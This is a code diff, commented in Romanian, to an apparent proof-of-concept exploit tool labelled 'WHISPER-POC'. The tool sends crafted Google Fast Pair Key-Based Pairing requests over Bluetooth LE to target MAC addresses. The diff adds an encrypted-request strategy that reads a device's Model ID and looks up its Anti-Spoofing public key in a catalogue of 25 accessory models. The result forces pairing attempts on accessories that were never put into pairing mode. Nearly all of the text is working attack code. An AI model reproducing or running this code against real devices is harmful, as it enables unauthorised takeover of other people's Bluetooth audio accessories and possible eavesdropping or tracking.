@@ -1,6 +1,7 @@
 using System;
 using System.Collections.Generic;
 using System.Globalization;
+using System.IO;
 using System.Linq;
 using System.Runtime.InteropServices.WindowsRuntime;
 using System.Security.Cryptography;
@@ -23,7 +24,8 @@ public enum WhisperPairStrategy
     Retroactive,         // 0x00 0x0A | adresă | seeker(6) | salt(2)
     Extended,            // 0x00 0x10 | adresă | salt(8) - răspuns extins
     NoFlags,             // 0x00 0x00 | adresă | salt(8) - fără niciun flag
-    InitiateBondingOnly  // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
+    InitiateBondingOnly, // 0x00 0x01 | adresă | salt(8) - doar bitul 0 (initiate bonding)
+    EncryptedSpec        // protocol oficial: ECDH P-256 + AES-128-ECB cu cheia Anti-Spoofing
 }
 
 public sealed class WhisperPairResult
@@ -62,6 +64,13 @@ public static class KeyBasedPairingProber
         string targetMac,
         string? seekerMac = null)
     {
+        if (strategy == WhisperPairStrategy.EncryptedSpec)
+        {
+            throw new ArgumentException(
+                "Strategia EncryptedSpec necesită cheia publică Anti-Spoofing; " +
+                "folosește FastPairEncryptedPairing.BuildRequest.", nameof(strategy));
+        }
+
         byte[] target = ParseMac(targetMac);
 
         byte flags = strategy switch
@@ -153,6 +162,7 @@ public static class KeyBasedPairingProber
         int timeoutSeconds = 15,
         int maxRetries = 3,
         int responseTimeoutSeconds = 12,
+        byte[]? providerPublicKey = null,
         CancellationToken ct = default)
     {
         var result = new WhisperPairResult { TargetMac = record.MacAddress };
@@ -259,6 +269,27 @@ public static class KeyBasedPairingProber
             foreach (var ch in charsResult.Characteristics)
                 Console.WriteLine($"     {ch.Uuid} | {ch.CharacteristicProperties}");
 
+            // Rezolvă cheia publică Anti-Spoofing pentru protocolul criptat:
+            // fie primită explicit, fie din catalogul celor 25 de modele, pe baza
+            // Model ID-ului citit din caracteristica FE2C1233.
+            if (providerPublicKey == null)
+            {
+                int? modelId = await TryReadModelIdAsync(charsResult);
+                if (modelId is int id)
+                {
+                    var model = FastPairCatalog.Find(LoadCatalog(), id);
+                    if (model != null)
+                    {
+                        providerPublicKey = Convert.FromHexString(model.PublicKeyHex);
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} ({model.Name}, {model.Vendor}): cheie Anti-Spoofing găsită.");
+                    }
+                    else
+                    {
+                        Console.WriteLine($"  -> [WHISPER-POC] Model ID 0x{id:X6} nu e în catalogul de 25 de modele; rămâne doar modul RAW.");
+                    }
+                }
+            }
+
             var characteristic = charsResult.Characteristics.FirstOrDefault(c =>
                 c.Uuid.ToString().Contains(KeyBasedPairingUuid, StringComparison.OrdinalIgnoreCase)) ??
                 charsResult.Characteristics.FirstOrDefault(c =>
@@ -339,7 +370,7 @@ public static class KeyBasedPairingProber
                     return result;
                 }
 
-                WhisperPairStrategy[] strategies =
+                var strategies = new List<WhisperPairStrategy>
                 {
                     WhisperPairStrategy.RawKbp,
                     WhisperPairStrategy.Retroactive,
@@ -348,13 +379,27 @@ public static class KeyBasedPairingProber
                     WhisperPairStrategy.InitiateBondingOnly,
                     WhisperPairStrategy.RawWithSeeker
                 };
+                if (providerPublicKey != null)
+                    strategies.Add(WhisperPairStrategy.EncryptedSpec);
 
                 foreach (var strategy in strategies)
                 {
                     ct.ThrowIfCancellationRequested();
                     pending = new TaskCompletionSource<byte[]>(TaskCreationOptions.RunContinuationsAsynchronously);
 
-                    var (request, sharedSecret) = BuildRequest(strategy, record.MacAddress);
+                    byte[] request;
+                    byte[] sharedSecret;
+                    if (strategy == WhisperPairStrategy.EncryptedSpec)
+                    {
+                        var encrypted = FastPairEncryptedPairing.BuildRequest(
+                            record.MacAddress, providerPublicKey!);
+                        request = encrypted.Payload;
+                        sharedSecret = encrypted.SessionKey;
+                    }
+                    else
+                    {
+                        (request, sharedSecret) = BuildRequest(strategy, record.MacAddress);
+                    }
                     string hexRequest = Convert.ToHexString(request);
                     Console.WriteLine($"  -> [WHISPER-POC] {strategy}: scriere {hexRequest}");
 
@@ -425,6 +470,51 @@ public static class KeyBasedPairingProber
             Console.WriteLine($"  -> [WHISPER-POC] {attempt}");
 
         return result;
+    }
+
+    private static IReadOnlyList<FastPairCatalog.Model> LoadCatalog()
+    {
+        string path = Path.Combine(AppContext.BaseDirectory, "fastpair_models.json");
+        return File.Exists(path) ? FastPairCatalog.Load(path) : Array.Empty<FastPairCatalog.Model>();
+    }
+
+    /// <summary>
+    /// Citește Model ID-ul Fast Pair din caracteristica FE2C1233 și îl
+    /// interpretează în ambele ordini de octeți, alegând varianta din catalog.
+    /// </summary>
+    private static async Task<int?> TryReadModelIdAsync(GattCharacteristicsResult charsResult)
+    {
+        var modelChar = charsResult.Characteristics.FirstOrDefault(c =>
+            c.Uuid.ToString().Contains("fe2c1233", StringComparison.OrdinalIgnoreCase));
+        if (modelChar == null ||
+            !modelChar.CharacteristicProperties.HasFlag(GattCharacteristicProperties.Read))
+            return null;
+
+        try
+        {
+            var read = await modelChar.ReadValueAsync(BluetoothCacheMode.Uncached);
+            if (read.Status != GattCommunicationStatus.Success || read.Value == null)
+                return null;
+
+            byte[] data = read.Value.ToArray();
+            if (data.Length < 3)
+                return null;
+
+            int little = data[0] | (data[1] << 8) | (data[2] << 16);
+            int big = (data[0] << 16) | (data[1] << 8) | data[2];
+            Console.WriteLine($"  -> [WHISPER-POC] Model ID din FE2C1233: {Convert.ToHexString(data)} " +
+                              $"(LE=0x{little:X6}, BE=0x{big:X6})");
+
+            var catalog = LoadCatalog();
+            if (FastPairCatalog.Find(catalog, little) != null) return little;
+            if (FastPairCatalog.Find(catalog, big) != null) return big;
+            return little;
+        }
+        catch (Exception ex)
+        {
+            Console.WriteLine($"  -> [WHISPER-POC] Citirea Model ID a eșuat: {ex.Message}");
+            return null;
+        }
     }
 
     private static byte[] ParseMac(string mac)
